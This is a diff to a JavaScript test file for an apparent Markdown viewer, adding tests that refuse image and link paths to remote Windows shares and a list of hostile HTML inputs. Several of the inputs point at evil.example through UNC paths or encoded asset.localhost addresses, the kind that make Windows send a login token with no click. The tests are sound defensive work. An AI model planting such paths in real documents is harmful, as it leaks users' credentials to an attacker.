@@ -610,9 +610,16 @@ test('UNC share links are absolute, not joined onto the document folder (Codex P
   // In Markdown, "\\" is an escaped backslash, so a UNC target is written \\\\server\\share\\next.md
   const href = renderedHref(String.raw`[x](\\\\server\\share\\next.md)`);
   assert(href === '%5C%5Cserver%5Cshare%5Cnext.md', 'renderer output changed: ' + href);
-  const r = linkAction(href, String.raw`C:\docs\a.md`);
+  const r = linkAction(href, String.raw`\\server\share\docs\a.md`);
   assert(r.type === 'markdown' && r.path === String.raw`\\server\share\next.md`, JSON.stringify(r));
   assert(isAbsoluteFsPath(String.raw`\\server\share\img.png`), 'images on shares are absolute too');
+});
+
+test('a link to a share is refused from a document that is not on it', () => {
+  const href = renderedHref(String.raw`[x](\\\\evil.example\\s\\next.md)`);
+  assert(linkAction(href, String.raw`C:\docs\a.md`).type === 'ignore', 'local document');
+  assert(linkAction(href, String.raw`\\corp\docs\a.md`).type === 'ignore', 'document on another share');
+  assert(linkAction(href, '/Users/me/a.md').type === 'ignore', 'macOS document');
 });
 
 // Image sources as marked emits them (percent-encoded), resolved by the real helper
@@ -627,7 +634,33 @@ test('resolveAssetPath is used by rewriteRelativeAssets', () => {
 test('UNC image source is decoded and kept absolute (Codex P2)', () => {
   const src = renderedSrc(String.raw`![x](\\\\server\\share\\img.png)`);
   assert(src === '%5C%5Cserver%5Cshare%5Cimg.png', 'renderer output changed: ' + src);
-  assert(resolveAssetPath(src, String.raw`C:\docs`) === String.raw`\\server\share\img.png`);
+  assert(resolveAssetPath(src, String.raw`\\server\share\docs`) === String.raw`\\server\share\img.png`);
+  assert(resolveAssetPath(src, String.raw`\\SERVER\Share`) === String.raw`\\server\share\img.png`, 'share names ignore case');
+});
+
+// Opening a path on a network share makes Windows connect to that server and
+// send the user's login token, with no click.
+test('images on another computer\'s share are refused', () => {
+  for (const [src, base] of [
+    [String.raw`\\evil.example\s\a.png`, String.raw`C:\docs`],
+    ['%5C%5Cevil.example%5Cs%5Ca.png', String.raw`C:\docs`],
+    ['/%2Fevil.example/s/a.png', String.raw`C:\docs`],
+    ['%5C/evil.example/s/a.png', String.raw`C:\docs`],
+    [String.raw`\\evil.example\s\a.png`, String.raw`\\corp\docs`],
+    [String.raw`\\evil.example\s\a.png`, '/Users/me/docs'],
+    [String.raw`\\?\UNC\evil.example\s\a.png`, String.raw`\\?\UNC\corp\docs`],
+    [String.raw`\\.\UNC\evil.example\s\a.png`, String.raw`C:\docs`],
+  ]) {
+    assert(resolveAssetPath(src, base) === null, `followed ${src} from ${base}: ${resolveAssetPath(src, base)}`);
+  }
+});
+
+test('local images and images on the document\'s own share still resolve', () => {
+  assert(resolveAssetPath('pic.png', String.raw`C:\docs`) === String.raw`C:\docs\pic.png`);
+  assert(resolveAssetPath('C:/img/a.png', String.raw`C:\docs`) === 'C:/img/a.png');
+  assert(resolveAssetPath('/Users/me/a.png', '/Users/me/docs') === '/Users/me/a.png');
+  assert(resolveAssetPath(String.raw`..\img\a.png`, String.raw`\\corp\docs\notes`) === String.raw`\\corp\docs\img\a.png`);
+  assert(resolveAssetPath(String.raw`\\corp\docs\img\a.png`, String.raw`\\corp\docs\notes`) === String.raw`\\corp\docs\img\a.png`);
 });
 
 test('image filename with spaces is decoded before joining', () => {
@@ -820,6 +853,15 @@ const HOSTILE = [
   ['text that drags the window', '<div data-tauri-drag-region>text</div>', /drag-region/i],
   ['css that drags the window', '<div style="-webkit-app-region:drag">text</div>', /app-region/i],
   ['escaped css that drags the window', '<div style="-webkit-app-regi\\6f n:drag">text</div>', /app-regi/i],
+  // The file-loading address itself, written into the file, reaches disk (and on
+  // Windows a network share) before anything else can check the path.
+  ['asset address in an image', '<img src="http://asset.localhost/%5C%5Cevil.example%5Cs%5Ca.png">', /asset/i],
+  ['asset address in srcset', '<img srcset="https://asset.localhost/%5C%5Cevil.example%5Cs%5Ca.png 2x">', /asset/i],
+  ['asset address in css', '<div style="background:url(http://asset.localhost/%5C%5Cevil.example%5Cs%5Ca.png)">x</div>', /asset/i],
+  ['asset address in an svg image', '<svg><image href="http://asset.localhost/%5C%5Cevil.example%5Cs%5Ca.png"/></svg>', /asset/i],
+  ['encoded asset host', '<img src="http://asset%2Elocalhost/%5C%5Cevil.example%5Cs%5Ca.png">', /asset/i],
+  ['full-width dot in asset host', '<img src="http://asset\uFF0Elocalhost/%5C%5Cevil.example%5Cs%5Ca.png">', /asset/i],
+  ['asset scheme', '<img src="asset://localhost/%2FUsers%2Fme%2Fa.png">', /asset/i],
 ];
 for (const [name, md, bad] of HOSTILE) {
   test(`hostile Markdown is neutralized: ${name}`, () => {
